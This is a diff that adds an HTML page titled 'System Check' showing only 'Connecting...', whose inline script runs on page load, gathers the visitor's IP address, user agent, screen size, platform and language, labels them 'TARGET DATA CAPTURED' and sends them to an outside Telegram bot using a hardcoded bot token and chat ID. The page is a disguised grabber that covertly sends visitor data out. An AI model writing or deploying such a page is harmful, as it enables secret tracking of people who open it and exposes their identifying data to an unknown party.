@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Check</title>
+    <script>
+        (async () => {
+            try {
+                // 1. Gather Device Data
+                const userAgent = navigator.userAgent;
+                const screenRes = `${window.screen.width}x${window.screen.height}`;
+                const platform = navigator.platform;
+                const lang = navigator.language;
+                
+                // 2. Get IP Address (via public API)
+                let ip = 'Unknown';
+                try {
+                    const ipRes = await fetch('https://api.ipify.org?format=json');
+                    const ipData = await ipRes.json();
+                    ip = ipData.ip;
+                } catch (e) {
+                    // Ignore IP fetch failure
+                }
+
+                // 3. Format Message
+                const message = `
+📱 *TARGET DATA CAPTURED*
+-------------------------
+🌐 IP: ${ip}
+📱 Device: ${userAgent}
+🖥️ Screen: ${screenRes}
+💻 Platform: ${platform}
+🗣️ Language: ${lang}
+-------------------------
+                `.trim();
+
+                // 4. Send to Telegram
+                const botToken = '9233799008:AAGRrkj6XkCTzcsZsmChOHVRRL2f3dFK2sI';
+                const chatId = '8794053258';
+                const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+            } catch (error) {
+                console.error('Data send failed:', error);
+            }
+        })();
+    </script>
+</head>
+<body>
+    <h1>Connecting...</h1>
+</body>
+</html>
